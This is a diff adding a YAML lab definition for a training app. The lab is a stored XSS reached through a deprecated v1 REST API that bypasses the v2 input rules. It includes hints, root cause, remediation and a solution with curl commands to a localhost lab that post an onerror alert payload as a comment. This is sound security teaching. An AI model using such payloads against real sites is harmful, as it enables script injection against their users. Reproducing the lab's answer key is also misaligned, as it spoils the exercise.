@@ -1,0 +1,99 @@
+id: rest-v1-task-comments
+order: 36
+title: Stored XSS through the v1 API that is still live
+category: rest-api
+technique: stored
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v1 (deprecated) beside /api/v2
+  docs: /api/v2/openapi.json
+difficulty: intermediate
+summary: Task comments are plain text by the rules of API v2 and the web form. The deprecated v1 API still answers.
+description: |
+  Task pages (`/tasks/{id}`) show a comment thread. The web form and `POST /api/v2/tasks/{id}/comments` refuse
+  `<` and `>`, and the page relies on that. The v2 documentation says v1 is deprecated — not that it is gone.
+
+  Make script run when **Priya Shah** opens task 19, *Review carrier API rate limits*.
+application:
+  feature: Task comments
+  route: /tasks/19
+  method: POST /api/v1/tasks/:id/comments (store) → GET /tasks/:id (render)
+vulnerable_input:
+  source: JSON request body of the deprecated v1 route
+  name: text
+output_context: HTML element content (comment body, printed with <%- %> after link detection)
+sink: commentHtml() in routes/tasks.js, printed in views/tasks/show.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-1059
+      name: Insufficient Technical Documentation
+learning_objectives:
+  - Look for older API versions that still answer beside the documented one.
+  - Map a v2 operation to its v1 shape (different field names) from headers, errors and the v2 document.
+  - Understand why input rules on one path do not protect output shared by every path.
+prerequisites:
+  - Completed "Stored XSS in an availability note set through the REST API".
+  - Your API key from the Developers page.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /tasks/19.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/tasks/19$
+  victim_steps:
+    - login: victim
+    - goto: /tasks/19
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-v1-task-comments). New comments are removed.
+  control_api: 'POST /control/activate {"labId": "rest-v1-task-comments", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/tasks.js
+  region: lab:rest-v1-task-comments
+  vulnerable: commentHtml() adds links to the stored text without encoding it, trusting the plain-text rule of API v2 and the form.
+  secure: commentHtml() HTML-encodes the comment first, then adds links, whichever API version wrote it.
+  secure_reference: services/app/src/routes/tasks.js (#region lab:rest-v1-task-comments, secure branch)
+  data_flow:
+    - 'Source: POST /api/v1/tasks/19/comments, body {"text": "…"} (v1 only checks that text is not empty)'
+    - 'Storage: task_comments.body (client = api-v1)'
+    - 'Transfer: GET /tasks/19 → commentHtml(c.body) → linkify(String(body))'
+    - 'Sink: <div class="comment-body"><%- c.html %></div>'
+  root_cause: >-
+    The page moved its safety into the input rules of the current API. A deprecated version still writes to
+    the same table without those rules, so the page prints unchecked text as HTML.
+  remediation: >-
+    Encode at output for every reader of the data; remove (or put the same checks on) every old API version
+    that writes to it, and inventory what is still answering.
+hints:
+  - A comment containing < is refused by the form and by API v2. Look at the answer headers of any API request, and at the v2 document's description.
+  - Request /api/v1. What does it say, and does it still accept requests?
+  - Old APIs often used other field names. A v1 error tells you which field it wants.
+solution:
+  payload: '<img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. `curl -i -H "Authorization: Bearer $KEY" http://localhost:8280/api/v1` answers with
+       `Deprecation: true`, a `Sunset` date and `"successor": "/api/v2"` — v1 is still live.
+    2. A v2-style body is refused by v1, and the error names the field it wants:
+       `curl -X POST http://localhost:8280/api/v1/tasks/19/comments -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" -d '{"body":"hi"}'`.
+    3. Post the comment through v1:
+       ```
+       curl -X POST http://localhost:8280/api/v1/tasks/19/comments \
+         -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"text":"<img src=x onerror=alert(document.domain)>"}'
+       ```
+    4. Run the victim simulation: Priya opens task 19 and the comment runs in her browser.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /tasks/19
+    - api:
+        method: POST
+        path: /api/v1/tasks/19/comments
+        json:
+          text: '<img src=x onerror=alert(document.domain)>'
